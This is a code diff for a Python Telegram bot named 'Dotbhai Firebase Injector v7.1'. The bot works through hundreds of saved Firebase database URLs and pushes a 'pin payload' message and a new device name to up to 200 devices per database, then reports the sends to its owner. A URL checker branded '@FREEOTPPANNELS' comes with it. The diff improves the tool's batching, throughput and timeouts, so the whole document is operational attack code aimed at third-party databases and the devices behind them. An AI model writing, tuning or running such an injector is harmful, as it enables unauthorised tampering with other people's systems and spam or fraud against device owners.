@@ -31,9 +31,10 @@ fb = FirebaseClient()
 _loop_running = False
 _loop_task: asyncio.Task | None = None
 _loop_lock = asyncio.Lock()
-_inject_lock = asyncio.Lock()   # prevents overlapping cycles
+_inject_lock = asyncio.Lock()
 
 CHECK_HEADER = "CHECK BY - @FREEOTPPANNELS 🔥\n"
+_cycle_cursor = 0  # round-robin index across all saved DBs
 
 
 def is_owner(update: Update) -> bool:
@@ -81,7 +82,7 @@ async def safe_send_text(bot, chat_id: int, text: str, parse_mode: str | None = 
 
 async def build_checker_text(urls: list[str]) -> str:
     lines = [CHECK_HEADER]
-    sem = asyncio.Semaphore(30)
+    sem = asyncio.Semaphore(40)
 
     async def check_one(u: str) -> str:
         async with sem:
@@ -107,82 +108,97 @@ async def send_checker_file(bot, chat_id: int, urls: list[str], caption: str):
     await bot.send_document(chat_id=chat_id, document=bio, caption=caption)
 
 
-async def inject_all_once(notify_dead: bool = False, app=None, only_new_urls: list[str] | None = None):
-    if _inject_lock.locked():
-        return "⏳ Previous cycle still running — skipped this tick."
-    async with _inject_lock:
-        dbs = await list_databases(working_only=False)
-        if only_new_urls:
-            url_set = set(only_new_urls)
-            dbs = [d for d in dbs if d["url"] in url_set]
-        if not dbs:
-            return "No databases to process."
+async def inject_batch(dbs_batch, app=None):
+    """Process up to 5 DBs, send owner log for each DB where send happened."""
+    s = await get_settings()
+    payload = make_pin_payload(s["sender"], s["message"])
+    new_name = s["device_name"]
 
-        s = await get_settings()
-        payload = make_pin_payload(s["sender"], s["message"])
-        new_name = s["device_name"]
+    total_dev = 0
+    total_ok = 0
+    lines = []
 
-        total_devices = 0
-        total_success = 0
-        lines = []
-        sent_logs = []
+    async def handle_db(db):
+        nonlocal total_dev, total_ok
+        url = db["url"]
+        auth = db.get("auth")
+        try:
+            r = await asyncio.wait_for(
+                fb.process_db(url, auth, payload, new_name, max_devices=200),
+                timeout=25.0,
+            )
+        except asyncio.TimeoutError:
+            r = {"ok": False, "devices": 0, "success": 0, "stats": None, "err": "timeout"}
+        except Exception as e:
+            r = {"ok": False, "devices": 0, "success": 0, "stats": None, "err": str(e)}
 
-        sem_db = asyncio.Semaphore(6)
+        if not r["ok"]:
+            lines.append(f"• {short(url)} — ⚠ timeout/unreachable (kept)")
+            return
 
-        async def handle_db(db):
-            nonlocal total_devices, total_success
-            url = db["url"]
-            auth = db.get("auth")
-            async with sem_db:
-                try:
-                    r = await fb.process_db(url, auth, payload, new_name)
-                except Exception as e:
-                    r = {"ok": False, "devices": 0, "success": 0, "stats": None, "err": str(e)}
-
-            if not r["ok"]:
-                await update_db_stats(url, {}, True)
-                lines.append(f"• {short(url)} — ⚠ unreachable (kept)")
-            else:
-                total_devices += r["devices"]
-                total_success += r["success"]
-                st = r.get("stats") or {}
-                await update_db_stats(url, st, True)
-                lines.append(
-                    f"• {short(url)} — {r['success']}/{r['devices']} "
-                    f"(T:{st.get('total', 0)} O:{st.get('online', 0)} F:{st.get('offline', 0)})"
-                )
-                if r["success"] > 0:
-                    sent_logs.append(
-                        f"{url}\n  DEVICES: {r['success']}/{r['devices']} | "
-                        f"T:{st.get('total',0)} O:{st.get('online',0)} F:{st.get('offline',0)}"
-                    )
-
-        for i in range(0, len(dbs), 6):
-            batch = dbs[i:i + 6]
-            await asyncio.gather(*(handle_db(db) for db in batch))
-            await asyncio.sleep(0.1)
-
-        report = (
-            f"✅ Cycle done — {total_success}/{total_devices} devices updated\n"
-            + "\n".join(lines)
+        st = r.get("stats") or {}
+        await update_db_stats(url, st, True)
+        total_dev += r["devices"]
+        total_ok += r["success"]
+        lines.append(
+            f"• {short(url)} — sent {r['success']}/{r['devices']} "
+            f"(T:{st.get('total',0)} O:{st.get('online',0)} F:{st.get('offline',0)})"
         )
 
-        if sent_logs and OWNER_ID and app:
+        if r["success"] > 0 and OWNER_ID and app:
             now = datetime.now().strftime("%d-%m-%Y %H:%M:%S")
             logtxt = (
                 f"📋 <b>SEND LOG — {now}</b>\n\n"
-                f"Message: <code>{s['message'][:200]}</code>\n"
-                f"Device Name: <code>{new_name}</code>\n\n"
-                + "\n\n".join(sent_logs)
+                f"<b>URL:</b> {url}\n"
+                f"<b>TOTAL DEVICE:</b> {st.get('total',0)} | "
+                f"<b>ONLINE:</b> {st.get('online',0)} | "
+                f"<b>OFFLINE:</b> {st.get('offline',0)}\n"
+                f"<b>SENT:</b> {r['success']}/{r['devices']} (this cycle)\n"
+                f"<b>Device Name:</b> <code>{new_name}</code>"
             )
             try:
-                for i in range(0, len(logtxt), 4000):
-                    await app.bot.send_message(OWNER_ID, logtxt[i:i + 4000], parse_mode="HTML")
-                    await asyncio.sleep(0.05)
+                await app.bot.send_message(OWNER_ID, logtxt, parse_mode="HTML")
             except Exception:
                 pass
 
-        return report
+    await asyncio.gather(*(handle_db(db) for db in dbs_batch))
+    return (
+        f"✅ Batch done — {total_ok}/{total_dev} devices updated\n" + "\n".join(lines)
+    )
+
+
+async def inject_all_once(notify_dead: bool = False, app=None, only_new_urls: list[str] | None = None):
+    """
+    One cycle: process up to 5 DBs (round-robin across all saved DBs).
+    Keeps loop fast so no timeout issues on 350+ DBs.
+    """
+    global _cycle_cursor
+    if _inject_lock.locked():
+        return "⏳ Previous cycle still running — skipped."
+    async with _inject_lock:
+        dbs = await list_databases(working_only=False)
+        if not dbs:
+            return "No databases to process."
+
+        if only_new_urls:
+            url_set = set(only_new_urls)
+            dbs = [d for d in dbs if d["url"] in url_set]
+
+        if not dbs:
+            return "No matching DBs."
+
+        batch_size = 5
+        if len(dbs) <= batch_size:
+            batch = dbs
+        else:
+            if _cycle_cursor >= len(dbs):
+                _cycle_cursor = 0
+            batch = dbs[_cycle_cursor:_cycle_cursor + batch_size]
+            _cycle_cursor += batch_size
+            if _cycle_cursor >= len(dbs):
+                _cycle_cursor = 0
+
+        return await inject_batch(batch, app=app)
 
 
 async def auto_loop(app):
@@ -191,7 +207,7 @@ async def auto_loop(app):
         start_ts = time.time()
         try:
             rep = await inject_all_once(notify_dead=False, app=app)
-            log.info("Loop report:\n%s", rep[:1200])
+            log.info("Loop report: %s", rep[:800])
         except Exception as e:
             log.exception("Loop error: %s", e)
         try:
@@ -273,11 +289,12 @@ async def start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     s = await get_settings()
     count = await count_databases()
     text = (
-        "🤖 <b>Dotbhai Firebase Injector v7.0.1 — Owner Panel</b>\n\n"
+        "🤖 <b>Dotbhai Firebase Injector v7.1 — Owner Panel</b>\n\n"
         f"Saved DBs: <b>{count}</b>\n"
         f"Loop interval: <b>{s['interval']}s</b> (Auto-loop ON)\n"
         f"Hourly report: <b>{REPORT_INTERVAL // 60} min</b>\n"
-        "Users get checker mode. You get send logs + full control."
+        "Batch size: 5 DBs / cycle | max 200 devices / DB / cycle\n"
+        "Instant user/admin reply. Send logs per DB."
     )
     await update.message.reply_text(text, reply_markup=main_menu_kb(), parse_mode="HTML")
 
@@ -657,7 +674,7 @@ def main():
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_text))
     app.add_handler(CallbackQueryHandler(button))
 
-    log.info("Dotbhai bot v7.0.1 booting...")
+    log.info("Dotbhai bot v7.1 booting...")
     app.run_polling(allowed_updates=Update.ALL_TYPES)
 
 
